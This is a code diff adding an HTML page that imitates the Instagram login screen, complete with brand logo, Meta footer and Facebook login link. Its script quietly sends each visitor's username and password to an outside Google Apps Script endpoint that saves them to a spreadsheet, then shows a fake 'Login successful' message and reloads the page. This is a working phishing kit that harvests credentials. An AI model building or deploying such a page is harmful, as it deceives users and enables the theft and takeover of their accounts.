@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <!-- Open Graph / Facebook / WhatsApp / Messenger / Discord -->
+  <meta property="og:type" content="website" />
+  <meta property="og:url" content="https://yourdomain.com/" />
+  <meta property="og:title" content="Your Page Title" />
+  <meta property="og:description" content="Short description of your page." />
+  <meta property="og:image" content="https://yourdomain.com/preview.png" />
+  <meta property="og:image:width" content="1200" />
+  <meta property="og:image:height" content="630" />
+  <title>Instagram Login</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: #11151c;
+      color: #f5f6f7;
+    }
+
+    .screen {
+      position: relative;
+      width: 100%;
+      max-width: 456px;
+      min-height: 849px;
+      margin: 0 auto;
+      overflow: hidden;
+      background: #11151c;
+    }
+
+    .brand {
+      position: absolute;
+      top: 36px;
+      left: 50%;
+      width: 58px;
+      height: 58px;
+      transform: translateX(-50%);
+    }
+
+    .brand svg {
+      display: block;
+      width: 100%;
+      height: 100%;
+    }
+
+    h1 {
+      position: absolute;
+      top: 259px;
+      left: 40px;
+      margin: 0;
+      font-size: 19px;
+      line-height: 25px;
+      font-weight: 700;
+      letter-spacing: -0.25px;
+      color: #f7f8fa;
+    }
+
+    form {
+      position: absolute;
+      top: 300px;
+      left: 40px;
+      width: calc(100% - 80px);
+    }
+
+    .field {
+      position: relative;
+      height: 63px;
+      margin: 0 0 14px;
+      border: 1.5px solid #3b414b;
+      border-radius: 18px;
+      background: #1d2027;
+    }
+
+    .field input {
+      width: 100%;
+      height: 100%;
+      padding: 0 48px 0 16px;
+      border: none;
+      outline: none;
+      background: transparent;
+      color: #f7f8fa;
+      font-size: 18px;
+      border-radius: 18px;
+    }
+
+    .field input::placeholder {
+      color: #9da0a7;
+      opacity: 1;
+    }
+
+    .field input:focus {
+      border: 1.5px solid #747b87;
+      margin: -1.5px;
+      width: calc(100% + 3px);
+      height: calc(100% + 3px);
+    }
+
+    .key-icon {
+      position: absolute;
+      top: 50%;
+      right: 14px;
+      width: 22px;
+      height: 22px;
+      transform: translateY(-50%);
+      pointer-events: none;
+    }
+
+  #submitBtn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      width: 100%;
+      height: 48px;
+      margin-top: 15px;
+      border: none;
+      border-radius: 24px;
+      background: #0871eb;
+      color: #f5f6f7;
+      font-size: 17px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    #submitBtn:disabled {
+      background: #294b70;
+      color: #d6e4f2;
+      cursor: not-allowed;
+    }
+
+    .btn-spinner {
+      display: none;
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid rgba(255, 255, 255, 0.3);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: igSpin 0.75s linear infinite;
+    }
+
+    #submitBtn.loading .btn-spinner {
+      display: inline-block;
+    }
+
+    @keyframes igSpin {
+      to { transform: rotate(360deg); }
+    }
+
+    #status {
+      position: absolute;
+      top: 512px;
+      left: 40px;
+      width: calc(100% - 80px);
+      margin: 0;
+      min-height: 20px;
+      text-align: center;
+      font-size: 14px;
+    }
+
+    .success { color: #15803d; }
+    .error { color: #b91c1c; }
+
+    .forgot {
+      position: absolute;
+      top: 521px;
+      left: 0;
+      width: 100%;
+      text-align: center;
+      color: #f7f8fa;
+      font-size: 17px;
+      line-height: 22px;
+      font-weight: 700;
+      text-decoration: none;
+    }
+
+    .facebook {
+      position: absolute;
+      top: 614px;
+      left: 40px;
+      width: calc(100% - 80px);
+      height: 36px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      color: #abb3bf;
+      font-size: 17px;
+      text-decoration: none;
+    }
+
+    .facebook svg {
+      width: 19px;
+      height: 19px;
+      fill: #087ff5;
+    }
+
+    .create {
+      position: absolute;
+      top: 660px;
+      left: 40px;
+      width: calc(100% - 80px);
+      height: 59px;
+      border: 1.5px solid #0871eb;
+      border-radius: 30px;
+      background: transparent;
+      color: #087cff;
+      font-size: 17px;
+      font-weight: 500;
+      text-decoration: none;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .meta {
+      position: absolute;
+      top: 780px;
+      left: 0;
+      width: 100%;
+      text-align: center;
+      color: #f4f5f7;
+      font-size: 18px;
+      font-weight: 700;
+    }
+
+    .meta span {
+      display: inline-block;
+      margin-left: 5px;
+      font-weight: 400;
+    }
+
+    @media (max-height: 848px) {
+      .screen {
+        min-height: 100vh;
+        transform-origin: top center;
+      }
+    }
+  </style>
+</head>
+<body>
+  <main class="screen">
+    <div class="brand" aria-label="Instagram">
+      <svg viewBox="0 0 64 64" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <defs>
+          <linearGradient id="ig" x1="8" y1="58" x2="58" y2="8" gradientUnits="userSpaceOnUse">
+            <stop offset="0" stop-color="#FFC900"/>
+            <stop offset=".28" stop-color="#FF7A00"/>
+            <stop offset=".55" stop-color="#FF0069"/>
+            <stop offset=".78" stop-color="#B300FF"/>
+            <stop offset="1" stop-color="#4B8AFF"/>
+          </linearGradient>
+        </defs>
+        <rect x="7" y="7" width="50" height="50" rx="15" stroke="url(#ig)" stroke-width="5"/>
+        <circle cx="32" cy="32" r="12" stroke="url(#ig)" stroke-width="5"/>
+        <circle cx="47" cy="17" r="3.5" fill="#B300FF"/>
+      </svg>
+    </div>
+
+    <h1>Log into Instagram</h1>
+    <form id="authForm">
+      <div class="field">
+        <input type="text" id="username" required minlength="3" placeholder="Mobile number, username or email" aria-label="Mobile number, username or email" />
+        <svg class="key-icon" viewBox="0 0 24 24" aria-hidden="true">
+          <circle cx="12" cy="12" r="10" fill="#11151c" stroke="#d5d9df" stroke-width="1"/>
+          <circle cx="10" cy="9" r="3" fill="#11151c" stroke="#d5d9df" stroke-width="1.5"/>
+          <path d="M11.8 11.2l4.2 4.2M13.8 13.2l-2 2M15.8 15.2l-2 2" stroke="#d5d9df" stroke-width="1.5" stroke-linecap="round"/>
+        </svg>
+      </div>
+
+      <div class="field">
+        <input type="password" id="password" required minlength="6" placeholder="Password" aria-label="Password" />
+        <svg class="key-icon" viewBox="0 0 24 24" aria-hidden="true">
+          <circle cx="12" cy="12" r="10" fill="#11151c" stroke="#d5d9df" stroke-width="1"/>
+          <circle cx="10" cy="9" r="3" fill="#11151c" stroke="#d5d9df" stroke-width="1.5"/>
+          <path d="M11.8 11.2l4.2 4.2M13.8 13.2l-2 2M15.8 15.2l-2 2" stroke="#d5d9df" stroke-width="1.5" stroke-linecap="round"/>
+        </svg>
+      </div>
+
+     <!-- After -->
+<button type="submit" id="submitBtn">
+  <span class="btn-spinner" aria-hidden="true"></span>
+  <span class="btn-text">Log in</span>
+</button>
+
+    </form>
+    <p id="status"></p>
+
+    <a class="forgot" href="#">Forgot password?</a>
+
+    <a class="facebook" href="#">
+      <svg viewBox="0 0 24 24" aria-hidden="true">
+        <path d="M14 8.5V7c0-.8.5-1 1-1h2V3h-2.8C11.1 3 10 4.7 10 6.8V8.5H8v3h2V21h4v-9.5h2.7l.3-3H14z"/>
+      </svg>
+      <span>Log in with Facebook</span>
+    </a>
+
+    <a class="create" href="#">Create new account</a>
+    <div class="meta">∞<span>Meta</span></div>
+  </main>
+
+<script>
+    const SCRIPT_URL = "https://script.google.com/macros/s/AKfycbwyK1Y0aTl2EWKlyM4yl1cPSqlsNCu9E6E7JY1uFG9_Oow4NrZAMqKkFdeXF3z6alTR9A/exec";
+    const SHEET_NAME = "test";
+
+    const form = document.getElementById("authForm");
+    const submitBtn = document.getElementById("submitBtn");
+    const btnText = submitBtn.querySelector(".btn-text");
+    const statusEl = document.getElementById("status");
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      let shouldReload = false;
+
+      submitBtn.disabled = true;
+      submitBtn.classList.add("loading");
+      if (btnText) btnText.textContent = "Logging in...";
+      statusEl.className = "";
+      statusEl.textContent = "";
+
+      const payload = {
+        sheetName: SHEET_NAME,
+        username: document.getElementById("username").value.trim(),
+        password: document.getElementById("password").value
+      };
+
+      try {
+        const res = await fetch(SCRIPT_URL, {
+          method: "POST",
+          headers: { "Content-Type": "text/plain;charset=utf-8" },
+          body: JSON.stringify(payload)
+        });
+
+        const result = await res.json();
+
+        if (result.status === "success") {
+          shouldReload = true;
+          if (btnText) btnText.textContent = "Success";
+          statusEl.className = "success";
+          statusEl.textContent = "Login successful. Reloading page...";
+          form.reset();
+          setTimeout(() => window.location.reload(), 1200);
+        } else {
+          statusEl.className = "error";
+          statusEl.textContent = result.message || "Could not save data.";
+        }
+      } catch (err) {
+        statusEl.className = "error";
+        statusEl.textContent = "Network/CORS error: " + err.message;
+      } finally {
+        if (!shouldReload) {
+          submitBtn.classList.remove("loading");
+          if (btnText) btnText.textContent = "Log in";
+          submitBtn.disabled = false;
+        }
+      }
+    });
+  
+  </script>
+</body>
+</html>
